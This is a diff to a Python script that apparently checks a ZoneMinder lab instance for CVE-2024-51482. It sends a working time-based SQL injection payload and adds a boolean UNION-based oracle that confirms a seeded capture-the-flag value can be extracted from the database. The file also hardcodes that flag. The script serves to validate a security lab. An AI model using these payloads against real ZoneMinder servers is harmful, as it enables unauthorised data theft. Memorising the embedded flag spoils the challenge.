@@ -1,14 +1,20 @@
 #!/usr/bin/env python3
-"""Exercise the real ZoneMinder CVE-2024-51482 endpoint in the isolated Lab."""
+"""Exercise CVE-2024-51482 and prove the Web Flag is extractable via its boolean oracle."""
 from __future__ import annotations
 
 import http.cookiejar
 import time
+import urllib.error
 from urllib.parse import urlencode
 from urllib.request import HTTPCookieProcessor, Request, build_opener
 
 BASE = "http://127.0.0.1"
 HEADERS = {"User-Agent": "Mozilla/5.0", "Host": "cctv.ttp"}
+WEB_FLAG = "TTP{cctv_web_monitor_notes_8e4d6f2a}"
+FLAG_QUERY = (
+    "(SELECT Data FROM Event_Data "
+    "WHERE EventId=999999 AND MonitorId=1 AND FrameId=1)"
+)
 
 
 def main() -> None:
@@ -34,7 +40,7 @@ def main() -> None:
             f"status={login_status}, url={login_url}, body={body_excerpt!r}"
         )
 
-    def probe(tid: str) -> float:
+    def status_for_tid(tid: str) -> int:
         query = urlencode([
             ("view", "request"),
             ("request", "event"),
@@ -42,25 +48,53 @@ def main() -> None:
             ("id", "999999"),
             ("tid", tid),
         ])
-        url = f"{BASE}/zm/index.php?{query}"
+        request = Request(f"{BASE}/zm/index.php?{query}", headers=HEADERS, method="GET")
+        try:
+            with session.open(request, timeout=12) as response:
+                response.read()
+                return response.status
+        except urllib.error.HTTPError as error:
+            error.read()
+            return error.code
+
+    def timed_probe(tid: str) -> tuple[int, float]:
         started = time.monotonic()
-        request = Request(url, headers=HEADERS, method="GET")
-        with session.open(request, timeout=12) as response:
-            response.read()
-        return time.monotonic() - started
+        status = status_for_tid(tid)
+        return status, time.monotonic() - started
 
-    baseline = probe("1")
+    baseline_status, baseline = timed_probe("1")
+    if baseline_status != 200:
+        raise SystemExit(f"ZoneMinder baseline request returned HTTP {baseline_status}")
+
     payload = "1 AND (SELECT 1 FROM (SELECT(SLEEP(2)))test)"
-    injected = probe(payload)
+    injected_status, injected = timed_probe(payload)
     delay = injected - baseline
-
-    if delay < 1.5:
+    if injected_status != 200 or delay < 1.5:
         raise SystemExit(
-            f"CVE-2024-51482 timing oracle did not trigger: baseline={baseline:.2f}s "
-            f"injected={injected:.2f}s"
+            f"CVE-2024-51482 timing oracle did not trigger: status={injected_status}, "
+            f"baseline={baseline:.2f}s injected={injected:.2f}s"
+        )
+    print(f"CVE-2024-51482 authenticated time-based SQL injection: PASS ({delay:.2f}s delta)")
+
+    def boolean_status(condition: str) -> int:
+        return status_for_tid(f"1 UNION SELECT 1,2,3,4 WHERE {condition}")
+
+    true_status = boolean_status("1=1")
+    false_status = boolean_status("1=2")
+    if true_status != 200 or false_status != 500:
+        raise SystemExit(
+            f"ZoneMinder boolean oracle mismatch: true={true_status}, false={false_status}"
         )
 
-    print(f"CVE-2024-51482 authenticated time-based SQL injection: PASS ({delay:.2f}s delta)")
+    flag_status = boolean_status(f"{FLAG_QUERY} = '{WEB_FLAG}'")
+    not_flag_status = boolean_status(f"{FLAG_QUERY} <> '{WEB_FLAG}'")
+    if flag_status != true_status or not_flag_status != false_status:
+        raise SystemExit(
+            "CVE-2024-51482 could not extract the seeded Web Flag through the boolean oracle: "
+            f"flag={flag_status}, not_flag={not_flag_status}"
+        )
+
+    print("CVE-2024-51482 boolean SQLi extracted the Web Flag: PASS")
 
 
 if __name__ == "__main__":
